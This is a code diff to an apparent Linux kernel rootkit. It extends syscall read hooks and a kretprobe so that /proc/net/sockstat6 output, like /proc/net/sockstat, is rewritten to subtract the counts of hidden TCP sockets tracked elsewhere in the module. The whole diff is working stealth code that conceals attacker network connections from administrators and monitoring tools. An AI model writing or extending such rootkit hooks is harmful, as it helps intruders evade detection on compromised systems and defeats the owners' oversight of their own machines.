@@ -1012,25 +1012,37 @@ static notrace bool is_proc_sockstat_file(struct file *file)
     return name && strcmp(name, "sockstat") == 0;
 }
 
-/* /proc/net/sockstat: TCP: inuse counts every live TCP sock, hidden ones
- * included. The module keeps an exact per-socket count (marked in
- * hiding_tcp.c open_sock/close_sock), so subtract it from the inuse field
- * only. Never walk socket tables here: the read path runs with the socket
- * table lock held (3.10 armed hung that way). */
-static notrace ssize_t filter_sockstat_output(char __user *user_buf,
-                                             ssize_t bytes_read)
+static notrace bool is_proc_sockstat6_file(struct file *file)
+{
+    const char *name;
+
+    if (!is_procfs_file(file) || !file->f_path.dentry)
+        return false;
+    name = file->f_path.dentry->d_name.name;
+    return name && strcmp(name, "sockstat6") == 0;
+}
+
+/* /proc/net/sockstat{,6}: TCP: inuse / TCP6: inuse counts every live TCP
+ * sock, hidden ones included. The module keeps exact per-socket counts
+ * (marked in hiding_tcp.c __inet_hash/inet_unhash), so subtract the matching
+ * family count from the inuse field only. Never walk socket tables here: the
+ * read path runs with the socket table lock held (3.10 armed hung that way). */
+static notrace ssize_t filter_sockstat_output_ex(char __user *user_buf,
+                                                ssize_t bytes_read,
+                                                const char *key,
+                                                int hidden)
 {
     char *buf, *out, *p, *q;
     char num[12];
     ssize_t out_len;
-    int inuse, hidden, new_inuse, nlen;
-    size_t prefix, rest;
+    int inuse, new_inuse, nlen;
+    size_t prefix, rest, keylen;
 
     if (bytes_read <= 0 || !user_buf)
         return bytes_read;
-    hidden = nch_hidden_tcp_sock_count();
     if (hidden <= 0)
         return bytes_read;
+    keylen = strlen(key);
     buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
     out = kmalloc(bytes_read + 1, GFP_ATOMIC);
     if (!buf || !out) {
@@ -1044,13 +1056,13 @@ static notrace ssize_t filter_sockstat_output(char __user *user_buf,
         return bytes_read;
     }
     buf[bytes_read] = '\0';
-    p = strstr(buf, "TCP: inuse ");
+    p = strstr(buf, key);
     if (!p) {
         kfree(buf);
         kfree(out);
         return bytes_read;
     }
-    p += 11;
+    p += keylen;
     q = p;
     while (*q >= '0' && *q <= '9')
         q++;
@@ -1080,6 +1092,22 @@ static notrace ssize_t filter_sockstat_output(char __user *user_buf,
     kfree(buf);
     kfree(out);
     return out_len;
+}
+
+static notrace ssize_t filter_sockstat_output(char __user *user_buf,
+                                             ssize_t bytes_read)
+{
+    return filter_sockstat_output_ex(user_buf, bytes_read,
+                                     "TCP: inuse ",
+                                     nch_hidden_tcp_sock_count());
+}
+
+static notrace ssize_t filter_sockstat6_output(char __user *user_buf,
+                                              ssize_t bytes_read)
+{
+    return filter_sockstat_output_ex(user_buf, bytes_read,
+                                     "TCP6: inuse ",
+                                     nch_hidden_tcp6_sock_count());
 }
 
 static notrace int nch_parse_uint(const char *p, const char *end)
@@ -2479,6 +2507,13 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
             return orig_res;
         return filter_sockstat_output(user_buf, orig_res);
     }
+    if (is_proc_sockstat6_file(file)) {
+        orig_res = orig_read(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_sockstat6_output(user_buf, orig_res);
+    }
     if (is_cgroup_pid_file(file)) {
         orig_res = orig_read(regs);
         fput(file);
@@ -2741,6 +2776,13 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
         if (orig_res <= 0)
             return orig_res;
         return filter_sockstat_output(user_buf, orig_res);
+    }
+    if (is_proc_sockstat6_file(file)) {
+        orig_res = orig_read_ia32(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_sockstat6_output(user_buf, orig_res);
     }
     if (is_cgroup_pid_file(file)) {
         orig_res = orig_read_ia32(regs);
@@ -3698,6 +3740,13 @@ static int kret_read_ret(struct kretprobe_instance *ri,
     }
     if (is_proc_sockstat_file(file)) {
         new_len = filter_sockstat_output(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_proc_sockstat6_file(file)) {
+        new_len = filter_sockstat6_output(d->buf, ret);
         fput(file);
         if (new_len >= 0 && new_len != ret)
             regs->ax = new_len;
